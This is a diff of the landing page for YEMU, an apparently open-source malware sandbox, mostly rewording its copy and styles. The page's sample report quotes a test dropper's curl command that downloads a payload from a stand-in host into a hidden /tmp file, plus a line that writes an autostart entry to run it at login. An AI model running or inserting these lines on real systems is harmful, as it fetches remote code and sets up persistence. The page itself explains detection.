@@ -19,48 +19,48 @@ const run = [
   {
     code: 'curl -s -m 5 http://update.example-cdn.net/stage2 -o /tmp/.stage2',
     seen: [
-      ['It ran curl, a tool that droppers like.', 5],
+      ['It used curl to download something.', 5],
       ['It connected to a public address. YEMU’s fake internet answered, so nothing left the VM.', 15],
     ],
   },
   {
     code: "printf '…Exec=/tmp/.stage2' > ~/.config/autostart/updater.desktop",
-    seen: [['It wrote to a folder whose contents start at every login.', 20]],
+    seen: [['It set a program to start every time you log in.', 20]],
   },
   {
-    code: 'Both lines together',
+    code: 'Both of those',
     plain: true,
-    seen: [['It downloaded a file, then set up autostart. Ordinary software rarely does that.', 45]],
+    seen: [['Normal programs rarely download a file and then do that.', 45]],
   },
   {
-    code: 'The file itself',
+    code: 'The script itself',
     plain: true,
-    seen: [['It matches YEMU’s own dropper rule, a loose one that counts for little.', 1]],
+    seen: [['It matched one of YEMU’s weaker rules.', 1]],
   },
 ] as { code: string; plain?: boolean; seen: [string, number][] }[];
 const total = run.flatMap(({ seen }) => seen).reduce((sum, [, points]) => sum + points, 0);
 
 const records = [
-  ['Programs, files', 'eBPF, or strace where eBPF can’t run', 'Process Monitor and Sysmon, registry included'],
-  ['Network', 'A fake internet answers DNS, HTTP and TLS, and logs every request', 'The same'],
-  ['Disk', 'Every file that was created, changed or deleted, with dropped programs copied out', 'The same'],
-  ['Memory', 'Volatility 3 reads the guest’s RAM, and YARA scans the sample’s processes', 'The same'],
-  ['Screen', 'A screenshot every 5 seconds', 'The same'],
+  ['Programs', 'What it started and which files it touched. On Windows, the registry too.'],
+  ['Network', 'Every site it tried to reach. A fake internet answers, so the file thinks it’s online.'],
+  ['Files', 'What it created, changed or deleted. You get a copy of any program it left behind.'],
+  ['Memory', 'Code hiding in the VM’s memory, found with Volatility and YARA.'],
+  ['Screen', 'A screenshot every 5 seconds.'],
 ];
 ---
 
 <SiteLayout
-  title="YEMU: run suspicious files in a throwaway VM"
-  description="YEMU runs a file in a disposable virtual machine on your own PC, records what it does and scores it from 0 to 100. Free and open source, for Windows and Linux."
+  title="YEMU: see what a suspicious file does"
+  description="YEMU runs a suspicious file in a virtual machine on your PC, records what it does and scores it from 0 to 100. Free and open source, for Windows and Linux."
 >
   <div class="hero">
     <div class="wrap">
       <div class="pitch">
-        <h1>Run suspicious files in a throwaway VM.</h1>
-        <p>YEMU records what they do on your own PC, then scores them and shows why.</p>
+        <h1>See what a suspicious file does.</h1>
+        <p>YEMU runs it in a virtual machine on your PC, watches what happens and gives it a score.</p>
         <p class="actions">
           <a class="button" href="/download/">Download{release && ` YEMU ${release.version}`}</a>
-          <span>Free and open source, for Windows and Linux</span>
+          <span>Free and open source. Windows and Linux.</span>
         </p>
       </div>
       <div class="emu"><Emu /></div>
@@ -88,10 +88,10 @@ const records = [
 
   <section id="run" class="section">
     <div class="wrap">
-      <h2>That report, line by line</h2>
+      <h2>Why it got {total}</h2>
       <p class="text">
-        <a href={SAMPLE_URL}>dropper.sh</a> is a harmless test script in YEMU’s repo that acts like a dropper, the
-        small program that brings in the real malware. These are the lines that matter and what YEMU made of them.
+        <a href={SAMPLE_URL}>dropper.sh</a> is a harmless script we use for testing. It copies what real malware does:
+        download a file, then make it start on its own.
       </p>
       <table class="run">
         <thead>
@@ -116,13 +116,13 @@ const records = [
         </tbody>
         <tfoot>
           <tr>
-            <th scope="row" colspan="2">Malicious, because it’s 70 or more</th>
+            <th scope="row" colspan="2">70 or more is malicious</th>
             <td class="points">{total}</td>
           </tr>
         </tfoot>
       </table>
       <p class="text">
-        Every report explains itself this way, and you can change any of the points.
+        Every report shows its reasons. If you disagree with the points, change them.
         <a href="/docs/scoring/">How scoring works</a>
       </p>
     </div>
@@ -133,13 +133,13 @@ const records = [
       <h2>This runs real malware</h2>
       <div class="columns">
         <p>
-          The VM goes back to a clean snapshot before every run. Its network can’t reach yours, and if YEMU finds that
-          it could, the run stops before the sample starts. Nothing you analyze is uploaded.
+          Every run starts from a clean copy of the VM. The VM can’t reach your network, and YEMU checks that before it
+          starts the file. Nothing you analyze is uploaded.
         </p>
         <p>
-          That lowers the risk, but malware can still escape a VM, and some of it notices one and behaves. Use a PC
-          you’re willing to lose, and read the <a href="/security/#threat-model">threat model</a> first. YEMU is still
-          in development and isn’t hardened for production use.
+          It’s still risky. Malware can escape a VM, and some of it does nothing when it notices one. Use a PC you can
+          afford to lose, and read about <a href="/security/#threat-model">the risks</a> first. YEMU is still being
+          built and isn’t ready for production use.
         </p>
       </div>
     </div>
@@ -149,24 +149,19 @@ const records = [
     <div class="wrap">
       <h2>What it records</h2>
       <table class="records">
-        <thead>
-          <tr><td></td><th scope="col">In a Linux VM</th><th scope="col">In a Windows 11 VM</th></tr>
-        </thead>
         <tbody>
           {
-            records.map(([what, linux, windows]) => (
+            records.map(([what, how]) => (
               <tr>
                 <th scope="row">{what}</th>
-                <td data-vm="Linux">{linux}</td>
-                <td data-vm="Windows 11">{windows}</td>
+                <td>{how}</td>
               </tr>
             ))
           }
         </tbody>
       </table>
       <p class="text">
-        On your side, capa lists what the code is able to do, and Sigma and abuse.ch lists are checked against what it
-        did. <a href="/docs/what-a-run-records/">Everything in a report</a>
+        It works with Linux and Windows 11 VMs. <a href="/docs/what-a-run-records/">Everything in a report</a>
       </p>
     </div>
   </section>
@@ -176,8 +171,8 @@ const records = [
       <div>
         <h2>Set it up</h2>
         <p class="text">
-          You need QEMU and a CPU with virtualization turned on. <code>yemu doctor</code> tells you what’s missing, and
-          <code>yemu vm create</code> builds the VM for you.
+          You need QEMU, and virtualization turned on in your PC’s BIOS. <code>yemu doctor</code> tells you if
+          something’s missing. <code>yemu vm create</code> makes the VM for you.
         </p>
         <p class="text"><a href="/docs/install/">Install guide</a></p>
       </div>
@@ -188,9 +183,9 @@ const records = [
 
 <style>
   .hero {
-    /* amber down to the middle of the screenshot */
-    background: linear-gradient(var(--amber) calc(100% - 240px), var(--bg) calc(100% - 240px));
-    color: var(--ink);
+    /* coloured down to the middle of the screenshot */
+    background: linear-gradient(var(--top) calc(100% - 240px), var(--bg) calc(100% - 240px));
+    color: var(--top-text);
     padding: 40px 24px 0;
   }
   .hero .wrap {
@@ -221,12 +216,14 @@ const records = [
     font-size: 17px;
   }
   .hero .button {
-    background: var(--ink);
-    color: var(--paper);
+    background: var(--top-button);
+    color: var(--top-button-text);
   }
   .emu {
     align-self: end;
     margin-inline-end: 24px;
+    margin-bottom: -1px; /* no gap when the page is zoomed */
+    color: var(--top-mark);
   }
   .emu :global(svg) {
     display: block;
@@ -236,8 +233,13 @@ const records = [
     grid-column: 1 / -1;
   }
   .shot {
+    position: relative;
     display: block;
     width: 100%;
+  }
+
+  :global([data-theme='dark']) .shot {
+    outline: 1px solid var(--border);
   }
 
   .text {
@@ -323,17 +325,11 @@ const records = [
     text-align: start;
     vertical-align: top;
   }
-  .records thead th {
-    padding-block: 0 12px;
-  }
   .records tbody tr {
     border-top: 1px solid var(--border);
   }
   .records tbody th {
     width: 20%;
-  }
-  .records tbody td {
-    width: 40%;
   }
 
   .install {
@@ -349,7 +345,7 @@ const records = [
   @media (max-width: 760px) {
     .hero {
       padding: 20px 20px 0;
-      background: linear-gradient(var(--amber) calc(100% - 100px), var(--bg) calc(100% - 100px));
+      background: linear-gradient(var(--top) calc(100% - 100px), var(--bg) calc(100% - 100px));
     }
     .hero .wrap {
       display: block;
@@ -395,20 +391,12 @@ const records = [
       display: block;
       width: auto;
     }
-    .records thead {
-      position: absolute;
-      clip-path: inset(50%);
-    }
     .records tbody tr {
       padding-block: 16px;
     }
     .records tbody :is(th, td) {
       width: auto;
       padding: 2px 0;
-    }
-    .records td[data-vm]::before {
-      content: attr(data-vm) ': ';
-      color: var(--muted);
     }
   }
 </style>
